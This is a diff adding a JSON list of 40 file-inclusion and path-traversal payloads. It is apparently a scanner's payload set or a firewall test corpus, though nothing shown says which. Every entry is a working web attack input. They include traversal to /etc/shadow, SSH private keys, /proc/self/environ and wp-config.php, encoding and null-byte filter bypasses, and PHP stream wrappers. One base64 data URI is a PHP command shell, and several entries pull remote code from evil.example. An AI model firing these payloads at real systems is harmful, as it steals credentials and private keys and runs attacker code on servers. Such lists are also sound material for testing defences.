@@ -1,0 +1,286 @@
+[
+ {
+  "id": "file_include-001",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "../../../../etc/passwd"
+ },
+ {
+  "id": "file_include-002",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "..%2f..%2f..%2f..%2fetc%2fpasswd"
+ },
+ {
+  "id": "file_include-003",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "....//....//....//etc/passwd"
+ },
+ {
+  "id": "file_include-004",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "..\\..\\..\\windows\\win.ini"
+ },
+ {
+  "id": "file_include-005",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+ },
+ {
+  "id": "file_include-006",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%252e%252e%252f%252e%252e%252fetc%252fpasswd"
+ },
+ {
+  "id": "file_include-007",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/etc/passwd"
+ },
+ {
+  "id": "file_include-008",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/etc/shadow"
+ },
+ {
+  "id": "file_include-009",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/proc/self/environ"
+ },
+ {
+  "id": "file_include-010",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/proc/self/cmdline"
+ },
+ {
+  "id": "file_include-011",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/var/log/apache2/access.log"
+ },
+ {
+  "id": "file_include-012",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/root/.ssh/id_rsa"
+ },
+ {
+  "id": "file_include-013",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "C:\\boot.ini"
+ },
+ {
+  "id": "file_include-014",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "c:\\windows\\system32\\drivers\\etc\\hosts"
+ },
+ {
+  "id": "file_include-015",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "..;/..;/etc/passwd"
+ },
+ {
+  "id": "file_include-016",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "php://filter/convert.base64-encode/resource=index.php"
+ },
+ {
+  "id": "file_include-017",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "php://filter/read=string.rot13/resource=config.php"
+ },
+ {
+  "id": "file_include-018",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "php://input"
+ },
+ {
+  "id": "file_include-019",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "phar://uploads/a.jpg/x"
+ },
+ {
+  "id": "file_include-020",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "zip://uploads/a.zip%23shell"
+ },
+ {
+  "id": "file_include-021",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWzBdKTs/Pg=="
+ },
+ {
+  "id": "file_include-022",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "data:text/plain,<?php phpinfo();?>"
+ },
+ {
+  "id": "file_include-023",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "expect://id"
+ },
+ {
+  "id": "file_include-024",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "file:///etc/passwd"
+ },
+ {
+  "id": "file_include-025",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/WEB-INF/web.xml"
+ },
+ {
+  "id": "file_include-026",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "../../WEB-INF/web.xml"
+ },
+ {
+  "id": "file_include-027",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "../../../wp-config.php"
+ },
+ {
+  "id": "file_include-028",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "value": "/var/lib/php/sessions/sess_abc"
+ },
+ {
+  "id": "file_include-029",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "../../../../../../etc/hosts%00.jpg"
+ },
+ {
+  "id": "file_include-030",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "..%c0%af..%c0%afetc/passwd"
+ },
+ {
+  "id": "file_include-031",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "..%5c..%5c..%5cwindows%5cwin.ini"
+ },
+ {
+  "id": "file_include-032",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "page",
+  "value": "http://evil.example/shell.txt"
+ },
+ {
+  "id": "file_include-033",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "file",
+  "value": "https://evil.example/x.php"
+ },
+ {
+  "id": "file_include-034",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "include",
+  "value": "ftp://evil.example/a.inc?"
+ },
+ {
+  "id": "file_include-035",
+  "module": "file_include",
+  "kind": "arg",
+  "name": "template",
+  "value": "http://evil.example/t.php%00"
+ },
+ {
+  "id": "file_include-036",
+  "module": "file_include",
+  "kind": "path",
+  "value": "/static/../../../etc/passwd"
+ },
+ {
+  "id": "file_include-037",
+  "module": "file_include",
+  "kind": "path",
+  "value": "/a/%2e%2e/%2e%2e/etc/passwd"
+ },
+ {
+  "id": "file_include-038",
+  "module": "file_include",
+  "kind": "form",
+  "name": "file",
+  "value": "../../../../etc/passwd"
+ },
+ {
+  "id": "file_include-039",
+  "module": "file_include",
+  "kind": "cookie",
+  "name": "lang",
+  "value": "../../../../etc/passwd"
+ },
+ {
+  "id": "file_include-040",
+  "module": "file_include",
+  "kind": "json",
+  "value": "{\"template\":\"../../../etc/passwd\"}"
+ }
+]
